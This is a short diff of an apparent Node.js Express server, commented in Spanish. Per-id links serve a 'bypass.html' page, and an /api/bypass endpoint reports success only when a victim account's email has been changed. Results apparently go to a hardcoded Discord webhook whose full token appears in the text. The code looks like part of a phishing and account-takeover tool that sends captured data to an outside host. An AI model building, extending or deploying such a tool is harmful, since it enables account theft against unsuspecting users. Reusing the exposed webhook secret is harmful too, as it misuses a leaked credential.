@@ -15,7 +15,6 @@ if (!fs.existsSync(DB_FILE)) fs.writeFileSync(DB_FILE, JSON.stringify({}));
 const getLinks = () => JSON.parse(fs.readFileSync(DB_FILE, 'utf8'));
 const saveLinks = (links) => fs.writeFileSync(DB_FILE, JSON.stringify(links));
 
-// Webhook por defecto (El tuyo)
 const DEFAULT_WEBHOOK = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
 // === SEGURIDAD DEL DASHBOARD ===
@@ -223,11 +222,15 @@ app.post('/api/bypass', async (req, res) => {
     }]
   }).catch(() => {});
 
-  // EL FRONTEND SOLO RECIBIRÁ "SUCCESS" SI EL CORREO SE CAMBIÓ
   if (isValid && emailSuccess) return res.json({ success: true, logs });
   else return res.status(401).json({ success: false, error: 'No se pudo verificar el correo (None)', logs });
 });
 
+// === RUTAS DE NAVEGACIÓN ===
 app.get('/p/:id', (req, res) => { res.sendFile(path.join(process.cwd(), 'public', 'bypass.html')); });
+
+// ESTA ES LA LÍNEA MÁGICA QUE SOLUCIONA EL ERROR:
+app.get('/', (req, res) => { res.redirect('/bypass.html'); });
+
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, () => console.log(`Servidor en puerto ${PORT}`));
